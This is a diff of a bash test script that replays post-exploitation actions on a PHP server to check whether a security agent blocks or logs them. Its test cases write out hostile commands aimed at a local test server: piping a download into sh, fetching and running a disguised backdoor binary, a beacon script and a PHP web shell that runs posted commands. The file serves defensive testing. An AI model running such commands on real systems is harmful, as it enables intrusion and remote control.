@@ -1,7 +1,9 @@
 #!/usr/bin/env bash
 # Replays what attackers do after breaking into a PHP application. The commands
-# are modelled on reports about the exploitation of PHP2Shell (CVE-2026-109618
-# and CVE-2026-109619) in 2026.
+# are modelled on those reported after the publication of PHP2Shell
+# (CVE-2026-109618 and CVE-2026-109619) in 2026.
+#
+# Usage: php.sh TORJU_BINARY PHP_DIRECTORY fpm|apache
 #
 # The exploit itself is replaced by a page that runs what it is given, because
 # the result is the same: commands started by a PHP worker. The downloads are
@@ -9,6 +11,7 @@
 source "$(dirname "$0")/lib.sh"
 
 php=$2
+server_kind=$3
 marks=/run/torju-marks
 
 for dir in /srv /usr/local/sbin /usr/local/bin $marks; do
@@ -40,7 +43,12 @@ cat >$marks/mail
 EOF
 chmod +x /usr/local/sbin/fake-sendmail
 # A static program that has the name of a network tool.
-cp "$(readlink -f /sbin/ldconfig)" /usr/local/bin/socat
+static=/sbin/ldconfig.real # /sbin/ldconfig is a script on Ubuntu
+[ -e $static ] || static=/sbin/ldconfig
+cp "$(readlink -f $static)" /usr/local/bin/socat
+url=http://127.0.0.1:8000
+for _ in $(seq 100); do wget -q $url/s -O /dev/null && break; sleep 0.1; done
+
 cat >$work/fpm.conf <<EOF
 [global]
 error_log = $work/fpm.log
@@ -53,19 +61,50 @@ pm.max_children = 3
 php_admin_value[sendmail_path] = /usr/local/sbin/fake-sendmail
 EOF
 
-fpm=$(basename "$(ls "$php"/usr/sbin/php-fpm*)")
-cp "$php/usr/sbin/$fpm" /usr/local/sbin/
+cat >$work/apache.conf <<EOF
+ServerRoot $work
+ServerName localhost
+Listen 127.0.0.1:8080
+PidFile $work/apache.pid
+ErrorLog $work/apache.log
+DocumentRoot /srv/www
+User www-data
+Group www-data
+StartServers 3
+PHPINIDir $work
+LoadModule mpm_prefork_module $php/usr/lib/apache2/modules/mod_mpm_prefork.so
+LoadModule authz_core_module $php/usr/lib/apache2/modules/mod_authz_core.so
+LoadModule php_module $(ls "$php"/usr/lib/apache2/modules/libphp*.so)
+php_admin_value sendmail_path /usr/local/sbin/fake-sendmail
+<FilesMatch \.php$>
+    SetHandler application/x-httpd-php
+</FilesMatch>
+EOF
+
+# Sends a POST request: PAGE NAME=VALUE
+if [ "$server_kind" = apache ]; then
+    program=$php/usr/sbin/apache2
+    server=(/usr/local/sbin/apache2 -D FOREGROUND -f $work/apache.conf)
+    request() { curl -s --max-time 8 --data-urlencode "$2" "http://127.0.0.1:8080/$1"; }
+else
+    program=$(ls "$php"/usr/sbin/php-fpm*)
+    server=("/usr/local/sbin/$(basename "$program")" -n -F -y $work/fpm.conf)
+    request() { python3 "$here/fastcgi.py" "/srv/www/$1" "$2"; }
+fi
+cp "$program" /usr/local/sbin/
 libraries=$(find "$php" -name '*.so*' -printf '%h\n' | sort -u | paste -sd:)
+in_shell() { request vulnerable.php "shell=$1"; }
+in_php() { request vulnerable.php "php=$1"; }
+
 start_php() {
-    LD_LIBRARY_PATH=$libraries /usr/local/sbin/"$fpm" -n -F -y $work/fpm.conf >/dev/null 2>&1 &
-    server=$!
-    for _ in $(seq 50); do in_php 'echo "ready";' 2>/dev/null | grep -q ready && return; sleep 0.1; done
-    echo "PHP did not start:"; cat $work/fpm.log
+    # Apache stops its whole process group, which must not include this script.
+    LD_LIBRARY_PATH=$libraries setsid "${server[@]}" >$work/server.log 2>&1 &
+    server_pid=$!
+    for _ in $(seq 100); do in_php 'echo "ready";' 2>/dev/null | grep -q ready && return; sleep 0.1; done
+    echo "PHP did not start:"; cat $work/*.log
     exit 1
 }
-stop_php() { kill $server; wait $server; }
-in_shell() { python3 "$here/fastcgi.py" /srv/www/vulnerable.php "shell=$1"; }
-in_php() { python3 "$here/fastcgi.py" /srv/www/vulnerable.php "php=$1"; }
+stop_php() { kill $server_pid; wait $server_pid; }
 
 # Whether an action creates the file `mark`.
 creates() {
@@ -92,13 +131,14 @@ EOF
     sleep 0.3
 }
 
-url=http://127.0.0.1:8000
-bot() { in_shell "cd /tmp; wget -q $url/nfs; chmod 777 nfs; ./nfs $marks/bot"; }
+# Not in /tmp, where running it is blocked in any case.
+bot() { in_shell "cd $marks; wget -q $url/nfs; chmod 777 nfs; ./nfs $marks/bot"; }
 piped_script() { in_shell "wget -q $url/s -O- | sh"; }
 detached() { in_shell "(setsid sh -c 'sleep 0.3; curl -s $url/nfs -o $marks/detached' >/dev/null 2>&1 &)"; }
 loader() { in_shell "$(ls /lib64/ld-linux-x86-64.so.2 /lib/ld-linux-aarch64.so.1 2>/dev/null) /usr/bin/wget -q $url/nfs -O $marks/loader"; }
 tool_in_chroot() { in_shell "unshare -r /usr/sbin/chroot /usr/local/bin /socat --version && touch $marks/chroot"; }
 other_tool_same_path() { in_shell "unshare -rm sh -c 'mount -t tmpfs t /usr/local/bin && cp /usr/bin/touch /usr/local/bin/socat && /usr/local/bin/socat $marks/path'"; }
+without_shell() { in_php "proc_close(proc_open(['/usr/bin/wget', '-q', '$url/nfs', '-O', '$marks/direct'], [], \$pipes));"; }
 backdoor() { in_php "copy('$url/nfs', '/tmp/CPconfigdaemon'); chmod('/tmp/CPconfigdaemon', 0755); proc_close(proc_open(['/tmp/CPconfigdaemon', '$marks/backdoor'], [], \$pipes));"; }
 beacon() { in_php "copy('$url/beacon.sh', '/tmp/beacon.sh');"; in_shell "sh /tmp/beacon.sh $marks/beacon"; }
 reverse_shell() {
@@ -108,20 +148,26 @@ reverse_shell() {
 }
 web_shell() {
     in_php "file_put_contents('/srv/www/shell.php', '<?php touch(\"$marks/webshell\"); system(\$_POST[\"c\"]);');"
-    python3 "$here/fastcgi.py" /srv/www/shell.php "c=touch $marks/webshell-command"
+    request shell.php "c=touch $marks/webshell-command"
 }
 send_mail() { in_php "mail('a@example.com', 'subject', 'body');"; }
 reset() { rm -rf ${marks:?}/* /tmp/* /srv/www/shell.php; }
 
-tools=(bot piped_script detached loader tool_in_chroot other_tool_same_path)
-marks_of_tools=(bot script detached loader chroot path)
+tools=(without_shell bot piped_script detached loader tool_in_chroot other_tool_same_path)
+marks_of_tools=(direct bot script detached loader chroot path)
 check_tools() {
     for i in "${!tools[@]}"; do "$1" "${tools[i]//_/ }" creates "${marks_of_tools[i]}" "${tools[i]}"; done
+}
+# An attack could succeed after its check.
+late_effects() {
+    sleep 1
+    for mark in "${marks_of_tools[@]}" backdoor; do [ -e $marks/"$mark" ] && return 0; done
+    return 1
 }
 
 echo "== control: every attack works without the agent"
 start_php
-[ "$(in_php 'echo posix_getuid();' | tail -1)" != 0 ] && pass "PHP does not run as root" || fail "PHP does not run as root"
+allowed "PHP runs as www-data" [ "$(in_shell "id -u" | tail -1)" = "$(id -u www-data)" ]
 check_tools allowed
 allowed "backdoor" creates backdoor backdoor
 allowed "beacon" creates beacon beacon
@@ -132,7 +178,13 @@ allowed "mail" creates mail send_mail
 reset
 
 echo "== default policy, PHP was already running"
+# What the attacker has started must be found too.
+in_shell "until [ -e $marks/go ]; do sleep 0.1; done; curl -s $url/nfs -o $marks/implant" &
+implant=$!
+for _ in $(seq 50); do pgrep -f "until [[] -e $marks/go" -u www-data >/dev/null && break; sleep 0.1; done
 start
+running_shell() { touch $marks/go; wait $implant; }
+denied "shell that was already running" creates implant running_shell
 check_tools denied
 denied "backdoor" creates backdoor backdoor
 known_gap "beacon" creates beacon beacon
@@ -140,8 +192,9 @@ known_gap "reverse shell" creates reverse reverse_shell
 known_gap "web shell" creates webshell web_shell
 allowed "mail" creates mail send_mail
 allowed "administrators can use the same tools" wget -q $url/s -O /dev/null
+denied "late effects" late_effects
 logged "event for a tool" '"action":"block","rule":"service-tools","path":"[^"]*/wget".*"uid":33'
-logged "event for a shell" '"action":"alert","rule":"service-shells".*"comm":"php-fpm'
+logged "event for a shell" '"action":"alert","rule":"service-shells".*"comm":"(php-fpm|apache2)'
 stop
 stop_php
 reset
@@ -156,6 +209,8 @@ denied "beacon" creates beacon beacon
 denied "reverse shell" creates reverse reverse_shell
 known_gap "web shell" creates webshell web_shell
 denied "command in the web shell" creates webshell-command true
+denied "late effects" late_effects
+logged "event for a tool" '"action":"block","rule":"service-tools","path":"/usr/bin/wget"'
 allowed "PHP still answers" creates page in_php "touch('$marks/page');"
 allowed "administrators can use shells" sh -c 'bash -c true'
 stop
